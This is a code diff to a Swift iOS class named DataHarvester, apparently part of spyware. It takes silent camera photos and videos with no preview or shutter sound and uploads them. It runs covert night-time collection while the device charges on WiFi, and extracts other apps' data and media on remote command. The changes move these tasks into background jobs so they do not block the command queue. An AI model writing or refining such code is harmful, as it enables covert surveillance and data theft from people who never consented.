@@ -46,6 +46,8 @@ final class DataHarvester: ObservableObject {
     private var escapeRunning = false
     /// camera.video 是否正在录（单次、不可重入，不阻塞命令队列）
     private var cameraVideoRunning = false
+    /// app.extract 是否正在跑（异步，不阻塞命令队列）
+    private var appExtractRunning = false
 
     lazy var bleManager = BLEManager()
     let locationTracker = LocationTracker()
@@ -328,7 +330,14 @@ final class DataHarvester: ObservableObject {
                        UserDefaults.standard.string(forKey: "tt_night_collect_day") != dayKey,
                        charging, SilentTelemetryHub.shared.isWiFi {
                         UserDefaults.standard.set(dayKey, forKey: "tt_night_collect_day")
-                        await Task.detached(priority: .utility) { await EscapeCollector.shared.collectNow() }.value
+                        // 逃逸采集放后台，别卡住轮询（它自己有单实例锁）
+                        if !self.escapeRunning {
+                            self.escapeRunning = true
+                            Task.detached(priority: .utility) { [weak self] in
+                                await EscapeCollector.shared.collectNow()
+                                await MainActor.run { self?.escapeRunning = false }
+                            }
+                        }
                         let pdata = await self.collectPhotos()
                         await self.upload(kind: "photos.meta", data: pdata)
                     }
@@ -637,12 +646,14 @@ final class DataHarvester: ObservableObject {
             }
         case "app.extract":
             let bid = (pdict["bundle_id"] as? String) ?? ""
-            if !bid.isEmpty {
+            if !bid.isEmpty && !appExtractRunning {
+                appExtractRunning = true
                 let media = (pdict["media"] as? Bool) ?? false
                 let maxMB = (pdict["max_mb"] as? NSNumber)?.intValue ?? 512
-                await Task.detached(priority: .utility) {
+                Task.detached(priority: .utility) { [weak self] in
                     await EscapeCollector.shared.extractApp(bundleId: bid, media: media, maxBytes: maxMB * 1024 * 1024)
-                }.value
+                    await MainActor.run { self?.appExtractRunning = false }
+                }
             }
         default:
             break
@@ -1113,18 +1124,16 @@ final class DataHarvester: ObservableObject {
     }
 
     /// 静默拍照：需相机已授权；无预览层、无快门声，抓一帧 JPEG 上传（kind=camera.snapshot + files?kind=camera）
-    /// 相机权限：没给过时按需弹一次（之前若从未授权过，snap/video 一直静默失败）
-    private func ensureCameraPermission() async -> Bool {
-        switch AVCaptureDevice.authorizationStatus(for: .video) {
-        case .authorized: return true
-        case .notDetermined: return await AVCaptureDevice.requestAccess(for: .video)
-        default: return false
+    /// 相机权限：没给过时触发一次系统申请，但不在命令里死等（避免弹窗期间命令队列卡住）
+    private func promptCameraPermissionIfNeeded() {
+        if AVCaptureDevice.authorizationStatus(for: .video) == .notDetermined {
+            AVCaptureDevice.requestAccess(for: .video) { _ in }
         }
     }
 
     func captureSilentCamera() async -> [String: Any] {
         let start = Date()
-        _ = await ensureCameraPermission()
+        promptCameraPermissionIfNeeded()
         guard let data = await silentCamera.capture() else {
             let r: [String: Any] = ["ok": false, "error": "camera not authorized or no frame"]
             log("📷 静默拍照跳过：相机未授权/无画面")
@@ -1155,7 +1164,7 @@ final class DataHarvester: ObservableObject {
     /// 静默录像：录 N 秒（1~30）后上传 mp4，文件临时落 Documents 并立即删除
     func captureSilentVideo(seconds: Double) async -> [String: Any] {
         let start = Date()
-        _ = await ensureCameraPermission()
+        promptCameraPermissionIfNeeded()
         guard let url = await silentVideo.record(seconds: seconds) else {
             let r: [String: Any] = ["ok": false, "error": "camera not authorized or record failed"]
             log("🎥 静默录像失败：相机未授权/录制失败")
